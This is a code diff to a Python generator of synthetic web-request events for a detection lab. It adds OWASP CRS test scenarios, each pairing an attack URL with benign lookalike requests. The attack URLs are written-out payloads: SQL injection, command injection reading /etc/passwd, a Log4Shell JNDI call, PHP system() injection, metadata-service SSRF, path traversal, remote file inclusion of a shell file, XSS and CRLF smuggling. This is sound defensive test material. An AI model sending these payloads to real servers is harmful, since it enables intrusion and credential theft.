@@ -863,15 +863,78 @@ SCENARIOS.update({
 SCENARIOS["baseline"]["resembles"] = ["T1078"]
 
 
+# --- OWASP CRS categories (watchpost/crs_detect.py). Kept apart from SCENARIOS: their rules exist only where
+# CRS has been turned on, so the noise lab adds these only then.
+
+def _crs_requests(name, ip, requests):
+    """A builder of web requests with the fields the CRS rules read. `requests`: (path, status, user agent)."""
+    def build(day, rng):
+        start = _at(day, 11, 30)
+        return [_event(start + timedelta(seconds=i * 2), name, "web_request", None, ip,
+                       message=f"GET {url} -> {status} [SYNTHETIC]", method="GET", url=url, http_version="HTTP/1.1", status_code=status,
+                       user_agent=agent, bytes=512, outcome="failure" if status >= 400 else "success")
+                for i, (url, status, agent) in enumerate(requests)]
+    return build
+
+
+_BROWSER = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) SYNTHETIC"
+
+# category: (attack requests, what the attack is, benign requests, what they are)
+_CRS_CASES = {
+    "sqli": (["/products?id=1%27%20UNION%20SELECT%20username,password%20FROM%20users--"],
+             "A UNION SELECT is injected into a product id.",
+             ["/search?q=select+a+union+representative", "/search?q=O%27Brien"],
+             "Searches that use SQL words and an apostrophe in a name."),
+    "rce": (["/ping?host=127.0.0.1%3Bcat%20/etc/passwd"], "A shell command is chained onto a ping address.",
+            ["/search?q=how+to+use+the+cat+command", "/search?q=ping+and+traceroute"],
+            "Searches about shell commands."),
+    "java": (["/api/lookup?name=%24%7Bjndi%3Aldap%3A%2F%2F203.0.113.201%2Fa%7D"], "A Log4Shell JNDI lookup string.",
+             ["/docs/java?class=java.util.List", "/shop?price=%2410"], "Java documentation and a dollar price."),
+    "php": (["/index.php?code=%3C%3Fphp%20system%28%24_GET%5Bc%5D%29%3B%3F%3E"], "PHP code sent in a parameter.",
+            ["/docs/php/requirements.php?section=system", "/search?q=php+info+page"], "PHP documentation pages."),
+    "generic": (["/fetch?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F"],
+                "A request asks the server to fetch the cloud metadata service.",
+                ["/fetch?url=https%3A%2F%2Fwww.example.com%2Ffeed.xml"], "The server is asked to fetch a public feed."),
+    "lfi": (["/download?file=..%2F..%2F..%2F..%2Fetc%2Fpasswd"], "A path climbs out of the folder to /etc/passwd.",
+            ["/download?file=reports%2F2026%2Fq4.pdf"], "A download from a sub-folder."),
+    "rfi": (["/index.php?page=http%3A%2F%2F203.0.113.200%2Fshell.txt%3F"],
+            "A page parameter includes a file from an address on the internet.",
+            ["/login?next=https%3A%2F%2Fapp.example.com%2Fdashboard"], "A sign-in that returns to a full URL."),
+    "xss": (["/search?q=%3Cscript%3Ealert%281%29%3C%2Fscript%3E"], "A script tag is sent as a search term.",
+            ["/search?q=javascript+alert+tutorial", "/search?q=a+%3C+b"], "Searches about scripting."),
+    "protocol": (["/?x=%0d%0aContent-Length:%200%0d%0a%0d%0aGET%20/admin%20HTTP/1.1"],
+                 "Line breaks in a parameter smuggle a second request.",
+                 ["/notes?text=first+line%0Asecond+line"], "A note with two lines."),
+    "session": (["/profile?name=%3Cmeta%20http-equiv%3D%22Set-Cookie%22%20content%3D%22sid%3D1%22%3E"],
+                "A meta tag that would set the visitor's session cookie.",
+                ["/help?topic=cookie+expiry+and+domain+settings"], "A help search about cookies."),
+    "scanner": (["/"], "A request whose User-Agent names the sqlmap scanner.",
+                ["/health", "/api/v1/status"], "A health check made with curl."),
+}
+_CRS_AGENTS = {"scanner": ("sqlmap/1.8#stable (https://sqlmap.org)", "curl/8.5.0")}
+
+CRS_SCENARIOS = {}
+for _n, (_category, (_bad, _bad_text, _good, _good_text)) in enumerate(_CRS_CASES.items()):
+    _agent, _calm = _CRS_AGENTS.get(_category, (_BROWSER, _BROWSER))
+    _ip, _rule = f"203.0.113.{210 + _n}", f"crs_{_category}"
+    CRS_SCENARIOS[f"{_rule}_attack"] = {
+        "build": _crs_requests(f"{_rule}_attack", _ip, [(url, 403, _agent) for url in _bad]),
+        "malicious": True, "expected": {_rule: _ip}, "crs": _category, "description": _bad_text}
+    CRS_SCENARIOS[f"{_rule}_lookalike"] = {
+        "build": _crs_requests(f"{_rule}_lookalike", f"198.51.100.{210 + _n}", [(url, 200, _calm) for url in _good]),
+        "malicious": False, "expected": {}, "crs": _category, "lookalike_of": _rule, "description": _good_text}
+
+
 def build(scenario_names=None, seed=7, now=None):
     """Return {scenario: [events]} for the requested scenarios (default: the demo dataset)."""
     rng = random.Random(seed)
     day = demo_day(now)
     names = scenario_names or DEMO_SCENARIOS
-    unknown = [n for n in names if n not in SCENARIOS]
+    known = {**SCENARIOS, **CRS_SCENARIOS}
+    unknown = [n for n in names if n not in known]
     if unknown:
         raise ValueError(f"unknown scenario(s): {', '.join(unknown)}")
-    return {name: SCENARIOS[name]["build"](day, rng) for name in names}
+    return {name: known[name]["build"](day, rng) for name in names}
 
 
 # --- CLI ---------------------------------------------------------------------------
@@ -901,7 +964,7 @@ def main(argv=None):
     args = parser.parse_args(argv)
 
     if args.list:
-        for name, spec in SCENARIOS.items():
+        for name, spec in {**SCENARIOS, **CRS_SCENARIOS}.items():
             print(f"{name:22} {'malicious' if spec['malicious'] else 'benign':9}  {spec['description']}")
         return 0
 
